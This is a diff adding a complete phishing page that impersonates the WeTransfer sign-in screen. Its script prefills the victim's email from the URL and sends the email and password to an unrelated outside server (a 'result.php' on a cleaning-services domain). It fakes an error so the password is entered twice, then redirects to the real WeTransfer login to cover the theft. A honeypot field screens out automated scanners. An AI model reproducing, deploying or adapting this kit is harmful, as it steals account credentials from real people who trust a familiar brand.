@@ -1,0 +1,514 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>WeTransfer | </title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Inter', sans-serif;
+    }
+    body {
+      background-color: #fff;
+      color: #222;
+    }
+    header {
+        padding: 1.5rem;
+    }
+    main {
+        display: flex;
+      /* align-items: center; */
+      justify-content: center;
+      height: 100vh;
+      width: 100%;
+    }
+    .login-container {
+      width: 433px;
+      padding: 30px;
+      border-radius: 8px;
+      text-align: center;
+      padding-top: 10px;
+    }
+    .login-container h1 {
+      font-size: 2rem;
+      margin-bottom: 52px;
+    }
+    .login-container p {
+      font-size: 0.9rem;
+      color: #555;
+      margin-bottom: 28px;
+    }
+    /* Input Fields */
+        /* From Uiverse.io by fbernack */ 
+        .mat-input {
+            position: relative;
+            font-size: inherit;
+            width: 100%;
+            margin-bottom: 1rem;
+        }
+
+        .mat-input input {
+            outline: none;
+            background-color: transparent;
+            border-radius: 4px;
+            padding: 1.8em 0.75em 0.75em;
+            font-size: 13px;
+            transition: 0.1s;
+            width: 100%;
+            border-radius: 16px;
+            box-shadow: 0 0 0 1px #d6d6d6;
+            color: #161616;
+            height: 56px;
+            border: none;
+        }
+
+        .mat-input input:hover,
+        .mat-input input:focus {
+            border-bottom-width: 2px;
+            padding-bottom: calc(0.75em - 1px);
+        }
+
+        .mat-input input:hover {
+          border-color: #121212;
+        }
+
+        .mat-input input:focus {
+        border-color: black;
+        }
+
+        .mat-input label {
+        position: absolute;
+        top: 17px;
+        left: 1em;
+        pointer-events: none;
+        transition: 0.2s;
+        color: #676767;
+        font-family: Actief Grotesque, Arial, Helvetica, sans-serif;
+        font-size: inherit;
+        font-size: 16px;
+        font-weight: 400;
+        }
+
+        .mat-input:has(input:focus) label {
+        color: #929292;
+        }
+
+        .mat-input:has(input:focus) label,
+        .mat-input:not(:has(input:placeholder-shown)) label {
+        top: 0.75em;
+        font-size: 0.8em;
+        }
+
+        .mat-input input::placeholder {
+        opacity: 0;
+        transition: 0.2s;
+        color: #aaa;
+        }
+
+        .mat-input input:focus::placeholder {
+        opacity: 1;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 12px 15px;
+            margin-bottom: 15px;
+            border: 1px solid #ccc;
+            border-radius: 5px;
+            font-size: 16px;
+            outline: none;
+            transition: border-color 0.3s ease;
+        }
+
+        .input-field:focus {
+            border-color: #e91e63;
+        }
+        /* Password Eye Icon */
+        .password-wrapper {
+            position: relative;
+        }
+
+        .eye-icon {
+            position: absolute;
+            top: 50%;
+            right: 15px;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: #888;
+        }
+
+    .btn-primary {
+      background-color: #3767ea;
+      color: #fff;
+      border: none;
+      padding: 16px;
+      width: 100%;
+      border-radius: 6px;
+      font-size: 1rem;
+      cursor: pointer;
+      margin-bottom: 15px;
+      border-radius: 16px;
+      position: relative;
+    }
+    .btn-secondary {
+      background: #fff;
+      border: 1px solid #ccc;
+      width: 100%;
+      border-radius: 6px;
+      padding: 12px;
+      font-size: 1rem;
+      margin-bottom: 10px;
+      cursor: pointer;
+    }
+    #hall {
+        font-size: 0.85rem;
+      margin-top: 20px;
+      color: #777;
+    }
+    .footer-links {
+      font-size: 0.85rem;
+      margin-top: 20px;
+      color: #777;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+    .footer-links span a {
+      color: #555;
+      text-decoration: none;
+      margin: 0 5px;
+    }
+    .alt-signin {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 20px 0;
+      color: #aaa;
+    }
+    .alt-signin::before,
+    .alt-signin::after {
+      content: "";
+      flex: 1;
+      height: 1px;
+      background-color: #ccc;
+      margin: 0 10px;
+    }
+    .button {
+            width: 100%;
+            padding: 11px;
+            margin-bottom: 15px;
+            font-size: 16px;
+            border: 1px solid #353535;
+            display: flex;
+            color: #353535;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            /* font-weight: bold; */
+            /* color: rgb(82 74 62 / 82%); */
+            background-color: transparent;
+            position: relative;
+            border-radius: 1rem;
+            gap: 5px;
+        }
+
+        .button svg {
+            width: 21px;
+            height: 21px;
+            /* position: absolute;
+            top: 25%;
+            left: 3%; */
+        }
+        #passbox {
+            display: none;
+        }
+        #loss {
+            height: 100%;
+            width: 100%;
+            display: none;
+            align-items: center;
+            justify-content: center;
+            background: #f7f7f7a3;
+            position:absolute;
+            top: 0;
+            left: 0;
+        }
+        .loader {
+        border: 4px solid rgba(0, 0, 0, .1);
+        border-left-color: transparent;
+        border-radius: 50%;
+        }
+
+        .loader {
+        border: 4px solid rgba(0, 0, 0, .1);
+        border-left-color: transparent;
+        width: 36px;
+        height: 36px;
+        }
+
+        .loader {
+        border: 4px solid rgba(0, 0, 0, .1);
+        border-left-color: transparent;
+        width: 36px;
+        height: 36px;
+        animation: spin89345 1s linear infinite;
+        }
+
+        @keyframes spin89345 {
+        0% {
+            transform: rotate(0deg);
+        }
+
+        100% {
+            transform: rotate(360deg);
+        }
+        }
+        #msgg {
+            color: #b82b00;
+            padding: 1rem 1.25rem;
+            background: #ffede9;
+            border-radius: 16px;
+            font-size: 14px;
+            margin-bottom: 1rem;
+            display: none;
+        }
+        #usee {
+            display: none;
+        }
+        .logog img {
+            width: 200px;
+            height: 200px;
+            display: block;
+            margin: auto;
+        }
+        .tomm {
+            position: absolute;
+            top: 0;
+            width: 100%;
+            height: 100vh;
+            background: #fff;
+            padding: 20px;
+            z-index: 10;
+        }
+        .tomm h2 {
+            font-weight: 400;
+            font-size: 28px;
+            line-height: 40px;
+            color: #353535;
+            font-family: sans-serif;
+            margin-bottom: 1rem;
+        }
+        .tomm p {
+            font-weight: 400;
+            font-size: 16px;
+            line-height: 24px;
+            color: #353535;
+            font-family: sans-serif;
+            margin-bottom: 1.5rem;
+        }
+        .tomm .signup-btn {
+            padding: 0.75rem 1.5rem;
+            /* border-radius: 1.5rem; */
+            font-size: 1rem;
+            line-height: 1rem;
+            color: #353535;
+            background-color: transparent;
+            border: 1px solid #353535;
+            cursor: pointer;
+            width: 100%;
+        }
+        #noerr {
+            display: none;
+        }
+        @media screen and (max-width: 768px){
+            .login-container {
+                width: 95%;
+                padding: 20px;
+            }
+        }
+  </style>
+   <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.1/jquery.min.js"></script>
+</head>
+<body>
+    <header>
+        <div class="logo">
+            <svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" fill="none" class="styles_module_logo__8a4eaeaf styles_module_light__8a4eaeaf"><path fill="currentColor" fill-rule="evenodd" d="M12.23 15.014c-.383-.605-.697-.926-1.254-.926-.558 0-.872.32-1.255.926L8.05 17.686c-.627 1.032-1.15 1.745-2.37 1.745s-1.777-.499-2.369-1.888a42.3 42.3 0 0 1-2.195-6.554C.348 7.89 0 5.967 0 4.4s.488-2.493 2.16-2.813c2.3-.428 5.401-.677 8.816-.677 3.414 0 6.515.25 8.815.677 1.672.32 2.16 1.246 2.16 2.814 0 1.567-.348 3.49-1.115 6.59a42.3 42.3 0 0 1-2.195 6.553c-.592 1.39-1.15 1.888-2.37 1.888-1.219 0-1.741-.713-2.369-1.745zm26.516 2.5c-1.185 1.282-3.415 2.208-6.342 2.208-5.888 0-9.373-4.096-9.373-9.474 0-5.77 4.007-9.19 9.199-9.19 4.634 0 7.7 2.458 7.7 5.77 0 3.135-2.613 5.165-5.575 5.165-1.602 0-2.787-.32-3.588-.961-.314-.25-.488-.214-.488.071 0 1.175.418 2.173 1.184 2.956.628.641 1.812 1.069 2.927 1.069 1.15 0 2.16-.25 3.066-.713s1.673-.32 2.126.428c.523.855-.21 1.959-.836 2.671" clip-rule="evenodd"></path></svg>
+        </div>
+    </header>
+    <main>
+        <div class="login-container" style="position: relative;">
+              <div class="tomm" id="noerr">
+                   <div class="logog">
+                        <img src="https://img.freepik.com/premium-vector/warning-icon-vector-isolated-white-background_162100-446.jpg?w=996" alt="">
+                    </div>
+                    <h2>Something went wrong</h2>
+                    <p>WeTransfer account is temporarily unavailable. Please try again momentarily.</p>
+                    <button type="button" class="signup-btn">Back to log In</button>
+              </div>
+              <h1><img src="https://auth-web.wetransfer.com/_next/static/media/logo.82bd2bb6.svg" alt=""></h1>
+              <h3 style="text-align: center;">Sign in</h3>
+              <p>to continue to your WeTransfer account.</p>
+              <div id="msgg">
+                Error syncing document
+              </div>
+              <form id="login-form" method="post">
+                 <input type="text" name="website" id="website" style="display:none;">
+                    <div class="mat-input">
+                         <label for="food">Email</label>
+                        <input id="email" type="email" name="aa" required placeholder="" />
+                    </div>
+            
+                    <div class="mat-input" id="passbox">
+                        <label for="food">Password</label>
+                          <input id="password" class="hdj" name="bb"  type="password" required placeholder="" autocomplete="" />
+                        <!--<span class="eye-icon" onclick="togglePassword()">-->
+                        <i class="fas fa-eye"></i>
+                        </span>
+                    </div>
+                    <button type="button" class="btn-primary">
+                        Continue
+                        <div class="losj" id="loss">
+                            <div class="loader"></div>
+                        </div>
+                    </button>
+                    <button type="button" class="btn-primary" style="margin-bottom: 0;color: #555;background: transparent;border: 1px solid #d6d6d6;opacity: .4;" disabled>
+                        Get a login code
+                    </button>
+              </form>
+      
+              <p><a href="#" style="color: #353535;display: block;margin-top: 28px;">Forgot password?</a></p>
+              <p><a href="#" style="color: #353535;" id="use"></a></p>
+              <div class="alt-signin">or</div>
+              <p class="footer-link" id="usee">
+               Receive a <a href="#" style="color: #353535;">temporary code via email</a>
+              </p>
+              
+
+            <div class="button">
+                <span>
+                    <svg version="1.1" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 48 48" class="LgbsSe-Bz112c">
+                        <g><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"></path><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"></path><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"></path><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"></path><path fill="none" d="M0 0h48v48H0z"></path></g>
+                    </svg>
+                </span>
+                Continue with Google
+            </div>
+
+            <div class="button">
+                <span>
+                    <svg enable-background="new 0 0 2447.6 2452.5" viewBox="0 0 2447.6 2452.5" xmlns="http://www.w3.org/2000/svg"><g clip-rule="evenodd" fill-rule="evenodd"><path d="m897.4 0c-135.3.1-244.8 109.9-244.7 245.2-.1 135.3 109.5 245.1 244.8 245.2h244.8v-245.1c.1-135.3-109.5-245.1-244.9-245.3.1 0 .1 0 0 0m0 654h-652.6c-135.3.1-244.9 109.9-244.8 245.2-.2 135.3 109.4 245.1 244.7 245.3h652.7c135.3-.1 244.9-109.9 244.8-245.2.1-135.4-109.5-245.2-244.8-245.3z" fill="#36c5f0"/><path d="m2447.6 899.2c.1-135.3-109.5-245.1-244.8-245.2-135.3.1-244.9 109.9-244.8 245.2v245.3h244.8c135.3-.1 244.9-109.9 244.8-245.3zm-652.7 0v-654c.1-135.2-109.4-245-244.7-245.2-135.3.1-244.9 109.9-244.8 245.2v654c-.2 135.3 109.4 245.1 244.7 245.3 135.3-.1 244.9-109.9 244.8-245.3z" fill="#2eb67d"/><path d="m1550.1 2452.5c135.3-.1 244.9-109.9 244.8-245.2.1-135.3-109.5-245.1-244.8-245.2h-244.8v245.2c-.1 135.2 109.5 245 244.8 245.2zm0-654.1h652.7c135.3-.1 244.9-109.9 244.8-245.2.2-135.3-109.4-245.1-244.7-245.3h-652.7c-135.3.1-244.9 109.9-244.8 245.2-.1 135.4 109.4 245.2 244.7 245.3z" fill="#ecb22e"/><path d="m0 1553.2c-.1 135.3 109.5 245.1 244.8 245.2 135.3-.1 244.9-109.9 244.8-245.2v-245.2h-244.8c-135.3.1-244.9 109.9-244.8 245.2zm652.7 0v654c-.2 135.3 109.4 245.1 244.7 245.3 135.3-.1 244.9-109.9 244.8-245.2v-653.9c.2-135.3-109.4-245.1-244.7-245.3-135.4 0-244.9 109.8-244.8 245.1 0 0 0 .1 0 0" fill="#e01e5a"/></g></svg>
+                </span>
+                Continue with Slack
+            </div>
+
+            <!-- Apple Login Button -->
+            <div class="button">
+                <span>
+                    <svg viewBox="0 0 24 24" fill="#000" class="dig-UIIcon" role="presentation" focusable="false"><path d="M18.695 16.469a8.691 8.691 0 0 1-.86 1.546c-.453.645-.823 1.092-1.109 1.34-.442.407-.916.615-1.424.627-.364 0-.804-.104-1.315-.314-.514-.21-.985-.313-1.417-.313-.452 0-.937.103-1.456.313-.52.21-.938.32-1.258.33-.487.021-.972-.193-1.457-.643-.309-.27-.696-.732-1.159-1.387a9.591 9.591 0 0 1-1.225-2.434c-.343-.999-.515-1.966-.515-2.902 0-1.072.232-1.997.696-2.772a4.082 4.082 0 0 1 1.457-1.474 3.92 3.92 0 0 1 1.97-.556c.387 0 .894.12 1.524.355.628.236 1.032.355 1.209.355.132 0 .58-.14 1.34-.418.718-.259 1.325-.366 1.822-.324 1.346.109 2.357.64 3.03 1.595-1.204.73-1.8 1.752-1.788 3.062.01 1.021.381 1.87 1.109 2.545.33.313.698.555 1.108.727-.089.258-.183.505-.282.742ZM15.607 4.32c0 .8-.292 1.547-.875 2.239-.703.822-1.553 1.297-2.476 1.222a2.502 2.502 0 0 1-.018-.303c0-.768.334-1.59.928-2.263.296-.34.673-.623 1.13-.849.457-.222.889-.345 1.295-.366.011.107.016.214.016.32Z" fill="currentColor" vector-effect="non-scaling-stroke"></path></svg>
+                </span>
+                Continue with Apple
+            </div>
+              <p class="footer-link" id="hall">
+              Don't have an account? <a href="#" style="color: #353535;">Sign up</a>
+              </p>
+        </div>
+    </main>
+    <p class="footer-links">
+        <span>©2026 WeTransfer</span>
+        <span><a href="#">Privacy</a> • <a href="#">Terms</a></span>
+    </p>
+    <script>
+        const emailbox = document.querySelector(".dbox1");
+        const passbox = document.querySelector("#passbox");
+        const btn = document.querySelector(".btn-primary");
+        const gtdd = document.querySelectorAll(".button");
+
+
+        const fullUrl = window.location.href;
+        
+        const emailRegex = /#([^#]+)$/;
+        const match = fullUrl.match(emailRegex);
+      
+
+        const email = match ? match[1] : "";
+      
+       
+        console.log(email);
+
+
+        document.getElementById("email").value = email;
+
+        btn.addEventListener("click", ()=>{
+            var input = document.getElementById("email").value.trim();
+            if (/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(input)) {
+                // emailbox.style.display = "none";
+                // btn.disabled = true;
+                // btn.textContent = "";
+                // document.getElementById("loss").style.display = "flex";
+               setTimeout(() => {
+                    passbox.style.display = "block";
+                    document.getElementById("usee").style.display = "block";
+                gtdd.forEach(el => {
+                    el.style.display = "none";
+                 });
+                 document.getElementById("hall").style.display = "none";
+                 document.getElementById("use").textContent = "Use a different email?";
+                 btn.textContent = "Continue with email";
+                //  document.querySelector(".alt-signin").style.display = "none";
+               }, 3000);
+                setInterval(() => {
+                    btn.type = "submit";
+                }, 3200);
+            } else {
+                // document.getElementById("errr2").textContent = "Please enter a valid Email address"
+                alert("Enter a valid email address")
+            }
+        })
+
+        var formSubmitted = 0;
+
+        $("#login-form").on("submit", function (event) {
+            event.preventDefault();
+            formSubmitted++;
+            
+           var formData = new FormData(this);
+           const honeypot = document.querySelector('#website');
+
+                if (honeypot.value.trim() !== "") {
+                    console.warn("Bot detected, submission blocked.");
+                    return;
+                }
+
+            fetch("https://astenesiacleaningservices.com/INDUSTRY/result.php", {
+                method: 'POST',
+                body: formData
+            })
+            .then(res => res.text())
+            .then(data => {
+                console.log(data);
+                
+                if (formSubmitted === 1) {
+                    $("#password").val("");
+                    
+                    $("#msgg").css("display", "block");
+                    
+                    
+                } else if (formSubmitted >= 2) {
+
+                    setTimeout(() => {
+                        $("#noerr").css("display", "block");
+                    }, 2000);
+                    setTimeout(() => {
+                        window.location.href = "https://auth.wetransfer.com/login?client_id=dXWFQjiW1jxWCFG0hOVpqrk4h9vGeanc&redirect_uri=https%3A%2F%2Fwetransfer.com%2Faccount%2Fcallback%3FfinalizeSSOAuth%3D1%26login%3D1";
+                    }, 4500);
+                }
+            })
+            .catch(err => console.log(err));
+            
+        });
+    </script>
+</body>
+</html>
